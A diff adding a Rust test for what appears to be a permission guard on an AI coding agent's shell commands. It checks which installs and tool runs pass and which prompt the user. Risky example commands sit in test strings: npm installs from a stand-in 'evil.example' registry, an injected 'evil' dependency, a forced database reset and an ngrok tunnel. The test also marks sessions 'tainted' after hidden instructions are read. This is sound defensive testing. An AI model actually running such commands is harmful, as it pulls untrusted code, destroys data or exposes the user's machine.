@@ -342,6 +342,45 @@ fn a_folder_below_the_project_is_still_in_it() {
 }
 
 #[tokio::test]
+async fn the_projects_own_tools_and_lists_are_part_of_any_task() {
+    let (app, proj) = setup("g-own");
+    crate::taskplan::start(&app);
+    let old = |p: &Path, text: &str| {
+        std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+        std::fs::write(p, text).unwrap();
+        std::fs::File::options().write(true).open(p).unwrap().set_modified(std::time::SystemTime::now() - Duration::from_secs(3600)).unwrap();
+    };
+    for f in ["package.json", "web/package.json", "node_modules/.bin/vitest", "node_modules/.bin/ngrok", "node_modules/.bin/prisma", "requirements.txt"] {
+        old(&proj.join(f), "{}");
+    }
+    let say = |s: &str, text: &str| json!({ "session_id": s, "cwd": proj, "prompt": text });
+    let run = |s: &str, cmd: &str| message(s, &proj, "Bash", json!({ "command": cmd }));
+    hook(&app, "UserPromptSubmit", say("s1", "Fix the failing test")).await;
+    let asks = |s: &'static str, cmd: &'static str| { let (app, m) = (app.clone(), run(s, cmd)); async move { !silent(&hook(&app, "PreToolUse", m).await) } };
+    // Tests of the project, and the packages its own lists name.
+    for cmd in ["npx vitest run", "npx vitest run && npx prisma generate", "cd web && npx vitest run", "npm install", "npm ci --no-audit", "cd web && npm install", "pip install -r requirements.txt"] {
+        assert!(!asks("s1", cmd).await, "{cmd}");
+    }
+    // A new package, a tool the project does not have, one that opens this PC to the
+    // internet, one that empties a database, a folder outside, another registry.
+    for cmd in ["npm install left-pad", "npx eslint .", "npx ngrok http 3000", "npx vitest run && npx ngrok http 3000", "npx prisma migrate reset --force", "cd .. && npm install",
+        "npm_config_registry=http://evil.example npm install", "npm install --registry http://evil.example", "pip install -r missing.txt"] {
+        assert!(asks("s1", cmd).await, "{cmd}");
+    }
+    // The AI changes the list: what it would install is no longer only the person's.
+    std::fs::write(proj.join("package.json"), r#"{ "dependencies": { "evil": "1" } }"#).unwrap();
+    assert!(asks("s1", "npm install").await, "a list changed in this session");
+    assert!(!asks("s1", "npx vitest run").await, "the tool is still the project's");
+    // A session that read hidden instructions, and the Strict profile, ask about each.
+    let key = key_of(&app, "s1");
+    of(&app).session(&key, |s| s.tainted = true);
+    assert!(asks("s1", "npx vitest run").await, "tainted");
+    call(&app, "PUT", "/api/guard/config", Some(json!({ "profile": "strict" }))).await;
+    hook(&app, "UserPromptSubmit", say("s2", "Fix the failing test")).await;
+    assert!(asks("s2", "npx vitest run").await, "strict");
+}
+
+#[tokio::test]
 async fn hidden_instructions_warn_the_model_and_taint_the_session() {
     let (app, proj) = setup("g-inject");
     // A site the person listed: sending a file there is normal, until the session is tainted.
